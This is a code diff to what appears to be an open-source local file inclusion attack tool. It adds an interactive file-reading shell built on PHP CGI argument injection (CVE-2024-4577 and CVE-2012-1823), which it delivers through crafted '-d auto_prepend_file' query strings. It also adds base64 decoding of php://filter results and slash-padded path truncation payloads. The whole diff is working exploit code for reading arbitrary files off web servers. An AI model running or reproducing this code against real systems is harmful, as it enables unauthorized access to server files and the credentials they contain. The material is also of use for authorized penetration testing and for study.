@@ -3,6 +3,7 @@
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
+import base64
 import os
 import re
 from lib.logger import ANSIColors, ask_question, formatted_size, http_code_status
@@ -66,6 +67,14 @@ def run_lfi_shell(config, http_client, result):
                               batch=config.batch, answers=config.answers)
         chosen = findings[int(answer) - 1]
 
+    # CGI techniques bypass normal injection — handle separately
+    is_cgi = chosen.technique_type in (
+        'CVE-2024-4577 (PHP CGI)', 'CVE-2012-1823 (PHP CGI)')
+
+    if is_cgi:
+        _run_cgi_shell(config, http_client, chosen)
+        return
+
     # Get injection parts and index
     if chosen.param_name.startswith('#') and chosen.param_name.endswith('*'):
         # Manual marker: '#1*' -> index 0
@@ -85,11 +94,14 @@ def run_lfi_shell(config, http_client, result):
 
     # Build path prefix based on technique
     path_prefix = ''
+    b64_decode = False
+    st_slash_count = 0
+
     if chosen.technique_type == 'relative path':
         match = re.match(r'^(?:\.\./)+', chosen.payload)
         path_prefix = match.group(0) if match else '../' * chosen.move
 
-    if chosen.technique_type == 'php://filter wrapper':
+    elif chosen.technique_type == 'php://filter wrapper':
         question = "Whether to use the default Base64 encoding filter? [Y/n] "
         answer = ask_question(question, ['Y', 'n'], 'Y',
                               batch=config.batch, answers=config.answers)
@@ -97,8 +109,16 @@ def run_lfi_shell(config, http_client, result):
             custom_filter = input(
                 f"{ANSIColors.BOLD}Enter a filter (e.g., 'convert.base64-encode'): {ANSIColors.RESET}")
             path_prefix = f'php://filter/{custom_filter}/resource='
+            if 'base64' in custom_filter.lower():
+                b64_decode = True
         else:
             path_prefix = 'php://filter/convert.base64-encode/resource='
+            b64_decode = True
+
+    elif chosen.technique_type.startswith('path truncation'):
+        m = re.search(r'\((\d+) slashes\)', chosen.technique_type)
+        if m:
+            st_slash_count = int(m.group(1))
 
     suffix_ext = config.suffix_ext
 
@@ -134,6 +154,9 @@ def run_lfi_shell(config, http_client, result):
             payload = f"{path_prefix}{encoded_input}"
         elif chosen.technique_type == 'php://filter wrapper':
             payload = f"{path_prefix}{encoded_input}"
+        elif st_slash_count:
+            payload = _pad_st_path(encoded_input, st_slash_count,
+                                   config.os_type)
         else:
             payload = encoded_input
 
@@ -167,6 +190,13 @@ def run_lfi_shell(config, http_client, result):
 
         if match_res:
             content = match_res[0]
+            if b64_decode and content:
+                try:
+                    content = base64.b64decode(content).decode(
+                        errors='replace')
+                except Exception:
+                    config.logger.debug(
+                        "base64 decode failed, showing raw output")
             config.logger.debug(f"The size of file '{user_input}' is {formatted_size(content)}.")
             if len(content) == 0:
                 config.logger.warning(
@@ -179,6 +209,101 @@ def run_lfi_shell(config, http_client, result):
         else:
             config.logger.warning(
                 'Defined prefix/suffix not found in the page, no output matched.')
+
+
+def _run_cgi_shell(config, http_client, chosen):
+    """LFI shell for CVE-2012-1823 / CVE-2024-4577 techniques."""
+    target = config.target.parsed_url
+    extra = chosen.extra or {}
+    directive = extra.get('include_directive', 'auto_prepend_file')
+    first_d = extra.get('soft_hyphen_prefix', '-d')
+    cgi_path = extra.get('cgi_path', '')
+
+    if chosen.technique_type == 'CVE-2024-4577 (PHP CGI)':
+        base_url = f'{target.protocol}://{target.netloc}{cgi_path}'
+    else:
+        base_url = f'{target.protocol}://{target.netloc}{target.uri}'
+
+    if not config.detect_prefix and not config.detect_suffix:
+        config.logger.warning(
+            "Detected that '--detect-prefix' or '--detect-suffix' are not set; "
+            "by default, the entire webpage content will be captured.")
+
+    config.logger.info("To quit type 'x' or 'q' and press ENTER")
+
+    while True:
+        user_input = input('lfi-shell> ')
+        if user_input in ('x', 'q'):
+            return
+
+        file_path = user_input.replace(' ', '%20')
+        query = (f'{first_d}+cgi.force_redirect%3d0'
+                 f'+-d+cgi.redirect_status_env'
+                 f'+-d+{directive}%3d{file_path}')
+        exploit_url = f'{base_url}?{query}'
+
+        config.logger.payload(exploit_url)
+        resp = http_client.send_request(url_override=exploit_url)
+
+        if resp == '':
+            config.logger.warning(
+                "Request failed. Please check if the network is stable or "
+                "if it was blocked by WAF protection.", bold=True)
+            continue
+        if resp == 'Q':
+            return
+
+        if resp.status_code != 200:
+            config.logger.debug(
+                f'got the http code : {http_code_status(resp.status_code)}')
+
+        match_res = _extract_content(
+            resp.body, pre=config.detect_prefix, suf=config.detect_suffix)
+
+        if match_res:
+            content = match_res[0]
+            config.logger.debug(
+                f"The size of file '{user_input}' is "
+                f"{formatted_size(content)}.")
+            if len(content) == 0:
+                config.logger.warning(
+                    'Detected file size is 0, the file may not exist '
+                    'or access is denied.')
+
+            if config.dump:
+                _dump_file(config.target.parsed_url.domain,
+                           user_input, content)
+            else:
+                print(f"[*] '{user_input}' output:\n{content}\n")
+        else:
+            config.logger.warning(
+                'Defined prefix/suffix not found in the page, '
+                'no output matched.')
+
+
+def _pad_st_path(path, slash_count, os_type):
+    """Pad a path with repeated slashes for suffix truncation.
+
+    The total character count must match the slash_count that worked
+    during scanning.  Slashes are inserted at the first path separator.
+    """
+    sep_pos = path.find('/')
+    bs_pos = path.find('\\')
+    if bs_pos != -1 and (sep_pos == -1 or bs_pos < sep_pos):
+        idx, sep = bs_pos, '\\'
+    elif sep_pos != -1:
+        idx, sep = sep_pos, '/'
+    else:
+        if os_type == 'windows':
+            return path + '\\' * slash_count
+        return path + '/' * slash_count
+
+    before = path[:idx]
+    after = path[idx + 1:]
+    pad_needed = slash_count - len(before) - len(after)
+    if pad_needed < 1:
+        pad_needed = slash_count
+    return before + sep * pad_needed + after
 
 
 def _extract_content(data, pre='', suf=''):
